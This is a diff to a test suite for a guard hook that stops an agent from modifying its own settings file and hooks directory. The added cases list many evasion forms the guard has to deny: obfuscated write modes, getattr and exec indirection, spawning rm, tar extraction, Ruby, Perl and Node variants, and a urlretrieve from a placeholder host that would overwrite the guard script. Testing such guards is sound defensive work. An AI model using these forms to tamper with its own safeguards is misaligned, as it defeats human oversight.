@@ -2837,18 +2837,26 @@ class Fix18ProdGuard(R3Base):
 
     def test_24_read_only_python_naming_guard_paths_allowed(self):
         home = self.home
+        g = os.path.join(self.claude_home, "settings.json")
         for code in (
             "import os,json\nwith open(os.path.expanduser('~/.claude/agent-framework.local.json')) as f: c=json.load(f); print(len(c))",
             "import os,json\nLIT='~/.claude/agent-framework.local.json'\njson.load(open(os.path.expanduser(LIT), encoding='utf-8'))",
+            "import os,json\njson.load(open(os.path.expanduser('~/.claude/agent-framework.local.json'), encoding=\"utf-8\"))",
             "import os\nprint(os.listdir('%s/.claude/hooks'))" % home,
             "import sys\nfor l in sys.stdin:\n    if l.startswith('%s/.claude/hooks/'): print(l)" % home,
             "from pathlib import Path\nprint(Path('%s/.claude/settings.json').exists())" % home,
+            "open('%s', mode='r').read()" % g,
+            "print(open('%s','rb').read())" % g,
+            "import os\nprint(os.path.isfile('%s'), os.stat('%s').st_size)" % (g, g),
+            "from pathlib import Path\nprint(Path('%s/.claude/hooks').iterdir())" % home,
         ):
             cmd = "python3 - <<'EOF'\n%s\nEOF" % code
             self.assertNoDeny(self.sh(cmd), code)
 
-    def test_24_guard_literal_with_each_write_form_denied(self):
+    def test_24_python_write_and_evasion_forms_denied(self):
         g = os.path.join(self.claude_home, "settings.json")
+        h = os.path.join(self.claude_home, "hooks")
+        hp = os.path.join(h, "prod-guard.py")
         for code in (
             "open('%s','w')" % g,
             "from pathlib import Path\nPath('%s').write_text('x')" % g,
@@ -2856,9 +2864,53 @@ class Fix18ProdGuard(R3Base):
             "import shutil\nshutil.copy('/tmp/x','%s')" % g,
             "p='%s'\nopen(p, mode='a')" % g,
             "open('%s','r+')" % g,
-            "import os\nprint(os.listdir('%s/.claude/hooks'))\nopen('x','w')" % self.home,
+            "import os\nos.close(os.open('%s', os.O_WRONLY|os.O_TRUNC))" % g,
+            "import os\nos.close(os.open('%s', 513))" % g,
+            "open('%s','bw')" % g,
+            "open('%s','tw')" % g,
+            "open('%s','br+')" % g,
+            "open('%s','r+t')" % g,
+            "m=chr(119)\nwith open('%s',m) as f: f.write('x')" % g,
+            "m='r'+'+'\nopen('%s',m)" % g,
+            "import os\np='%s'\nm='w'\nopen(os.path.expanduser(p), m)" % g,
+            "from pathlib import Path\nPath('%s').touch()" % g,
+            "from pathlib import Path\nPath('%s').mkdir()" % h,
+            "from pathlib import Path\nPath('%s').rmdir()" % h,
+            "from pathlib import Path\nPath('%s').hardlink_to('/tmp/x')" % g,
+            "import os\nos.link('/tmp/x','%s')" % g,
+            "import os\nos.rmdir('%s')" % h,
+            "import os\nos.removedirs('%s')" % h,
+            "import os\ngetattr(os,'remove')('%s')" % g,
+            "import os\ngetattr(os,'replace')('/tmp/x','%s')" % g,
+            "import os\nos.execvp('rm',['rm','%s'])" % g,
+            "import os\nos.posix_spawnp('rm',['rm','%s'],os.environ)" % g,
+            "import pty\npty.spawn(['rm','%s'])" % g,
+            "import tarfile\ntarfile.open('/tmp/x.tar').extractall('%s')" % h,
+            "import urllib.request as u\nu.urlretrieve('http://x/y','%s')" % hp,
+            "import fileinput\nfor l in fileinput.input('%s', inplace=True): print(l)" % g,
+            "import logging\nlogging.FileHandler('%s')" % g,
+            "import codecs\nm='w'\ncodecs.open('%s', m)" % g,
+            "import io\nf=io.open('%s','r+t')\nf.writelines(['x'])" % g,
+            "import json\njson.dump({}, open('%s','w'))" % g,
+            "import os\nprint(os.listdir('%s'))\nexec('import os;os.remove(\"%s\")')" % (h, g),
+            "f = open('%s')\nprint(f.read())" % g,
+            "import os\np = os.path.expanduser('%s')\nwith open(p) as f: pass" % g,
         ):
             cmd = "python3 - <<'EOF'\n%s\nEOF" % code
+            self.assertDeny(self.sh(cmd), code)
+
+    def test_24_other_interpreters_get_no_stripping(self):
+        g = os.path.join(self.claude_home, "settings.json")
+        h = os.path.join(self.claude_home, "hooks")
+        for interp, code in (
+            ("ruby", "File.delete('%s')" % g),
+            ("ruby", "require 'fileutils'\nFileUtils.cp('/tmp/x','%s')" % g),
+            ("perl", "open(my $f,'>','%s');" % g),
+            ("node", "require('fs').createWriteStream('%s')" % g),
+            ("node", "require('fs').rmdirSync('%s')" % h),
+            ("node", "require('fs').readFileSync('%s')" % g),
+        ):
+            cmd = "%s - <<'EOF'\n%s\nEOF" % (interp, code)
             self.assertDeny(self.sh(cmd), code)
 
 
